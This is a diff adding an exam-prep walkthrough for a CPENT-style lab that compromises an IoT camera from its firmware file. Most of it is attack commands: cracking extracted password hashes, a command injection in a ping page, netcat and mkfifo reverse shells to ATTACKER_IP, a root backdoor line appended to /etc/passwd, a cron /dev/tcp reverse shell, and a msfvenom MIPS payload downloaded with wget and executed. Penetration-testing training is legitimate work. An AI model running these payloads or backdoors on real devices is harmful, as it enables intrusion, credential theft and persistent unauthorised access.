@@ -1,0 +1,198 @@
+✅ Context
+✅ Commands
+✅ WHERE to run
+✅ WHY you’re doing it
+🚀 IoT LAB SCENARIO (CPENT STYLE)
+🧠 SCENARIO
+
+You are given:
+
+Firmware file: camera_fw.bin
+Target device: IoT Camera
+Goal:
+Get remote shell
+Extract credentials
+Achieve root access
+🔹 PHASE 1: Firmware Analysis
+🟥 Run on: Attacker (Kali / AttifyOS)
+🔍 Step 1: Identify Firmware
+
+binwalk camera_fw.bin
+
+🎯 You See:
+SquashFS filesystem
+Embedded binaries
+
+👉 Means firmware contains full OS
+
+🔥 Step 2: Extract Everything
+
+binwalk -Me camera_fw.bin
+
+📂 Output Folder
+_camera_fw.bin.extracted/
+🔹 PHASE 2: Static Analysis
+🟥 Run on: Attacker
+📂 Enter Filesystem
+
+cd _camera_fw.bin.extracted/
+
+🔍 Find Credentials
+
+grep -r "password" .
+
+🎯 Output Example
+admin_password=admin123
+🔥 Check Shadow File
+
+cat etc/shadow
+
+👉 You find hashes → save for cracking
+
+🔥 Crack Password
+
+john shadow.txt --wordlist=/usr/share/wordlists/rockyou.txt
+
+🔹 PHASE 3: Identify Architecture
+🟥 Run on: Attacker
+🔍 Check Binary
+
+file bin/busybox
+
+🎯 Output
+MIPS architecture
+
+👉 IMPORTANT → Needed for payloads
+
+🔹 PHASE 4: Emulate Firmware (FAT)
+🟥 Run on: AttifyOS
+🔧 Start Toolkit
+
+cd ~/firmware-analysis-toolkit
+
+🔥 Run Firmware
+
+./fat.py ~/camera_fw.bin
+
+⏳ Output
+[+] Web interface at: http://localhost:8080
+🔹 PHASE 5: Access IoT Web Panel
+🟥 Run on: Browser
+🌐 Open
+
+http://localhost:8080
+
+🔐 Login
+
+Use found creds:
+
+admin : admin123
+🔹 PHASE 6: Find Vulnerability
+🟧 Run on: Web Interface / Burp
+You find:
+
+👉 Ping / Diagnostics page
+
+🔥 Test Injection
+
+; id
+
+🎯 Output
+uid=0(root)
+
+👉 BOOM — command injection confirmed
+
+🔹 PHASE 7: Get Reverse Shell
+🟥 Run on: Attacker (Kali)
+🎧 Start Listener
+
+nc -lvnp 4444
+
+🟧 Run on: Web Input
+🔥 Payload
+
+; nc ATTACKER_IP 4444 -e /bin/sh
+
+⚠️ If fails → use fallback
+
+mkfifo /tmp/f; nc ATTACKER_IP 4444 < /tmp/f | /bin/sh > /tmp/f 2>&1
+
+🎯 Result
+
+You get shell:
+
+# whoami
+root
+🔹 PHASE 8: Post Exploitation
+🟩 Run on: IoT Shell
+🔍 Check System
+
+uname -a
+
+🔍 Dump Config
+
+nvram show | grep password
+
+🎯 Output
+wifi_password=supersecret
+🔹 PHASE 9: Persistence
+🟩 Run on: Target
+🔥 Add Backdoor User
+
+echo 'hacker::0:0:root:/root:/bin/sh' >> /etc/passwd
+
+🔥 Cron Reverse Shell
+
+echo "* * * * * /bin/sh -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" >> /etc/crontab
+
+🔹 PHASE 10: Advanced (Optional – Payload)
+🟥 Run on: Attacker
+🔥 Generate MIPS Payload
+
+msfvenom -p linux/mipsle/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=4444 -f elf > shell.elf
+
+🟩 Transfer to Target
+
+wget http://ATTACKER_IP/shell.elf
+
+🟩 Execute
+
+chmod +x shell.elf
+./shell.elf
+
+🧠 FULL ATTACK FLOW (EXAM MEMORY)
+Firmware → Extract → Find Creds → Emulate → Login → Inject → Shell → Persist
+🔥 WHAT EXAMINER IS TESTING HERE
+Skill	What You Did
+Firmware analysis	binwalk
+Credential discovery	grep
+Emulation	FAT
+Web exploitation	command injection
+Shell access	reverse shell
+Persistence	passwd / cron
+⚠️ COMMON FAILURE POINTS
+
+❌ Not using -Me
+❌ Missing credentials in configs
+❌ Not testing input fields
+❌ Wrong reverse shell
+❌ Ignoring nvram
+
+💡 REAL CPENT THINKING
+
+When you see firmware:
+
+Extract EVERYTHING
+Look for creds
+Emulate
+Attack web panel
+Get shell
+🔥 FINAL TAKEAWAY
+
+🧠 Firmware is just a pre-exploited system waiting for you
+
+You already have:
+
+Configs
+Passwords
+Weak code
